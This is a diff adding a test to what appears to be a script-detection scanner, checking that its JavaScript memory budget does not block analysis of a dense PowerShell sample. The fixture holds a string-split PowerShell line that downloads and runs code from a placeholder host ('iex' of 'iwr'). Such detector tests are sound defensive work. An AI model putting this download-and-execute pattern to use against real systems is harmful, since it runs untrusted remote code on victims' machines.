@@ -686,3 +686,17 @@ test('loops: a return inside a function called from a fixed loop does not end th
   const { c } = jsWith(src, 'js');
   assert.ok(resolvedOf(c).includes('ababab!'), JSON.stringify(resolvedOf(c)));
 });
+
+test('gate: text too dense to read as JavaScript leaves the file\'s budget to its own language', async () => {
+  // Plain-text PowerShell whose JavaScript reading runs out of memory (a
+  // token a character); the PowerShell evaluator still reads it.
+  // (A comment naming `eval(` gives it JavaScript's large-script shape;
+  // the dense part is a comment to PowerShell.)
+  const src = '$u = "ht" + "tp://dense.example" + ".invalid/a"\niex ("iwr " + $u)\n# eval(x) is not used here\n# ' + '1,'.repeat(450000) + '1\n';
+  const d = new Det();
+  const f = await d.scan(src, new TextEncoder().encode(src), { fileType: '', formatTag: 'plaintext' });
+  const b = d._finderBudget.scriptEval;
+  assert.ok(b.mem <= b.maxMem && b.kind !== 'memory', 'memory given back: ' + b.mem + ' ' + b.kind);
+  const texts = layerTexts(f).join('\n');
+  assert.match(texts, /dense\.example\.invalid/);
+});
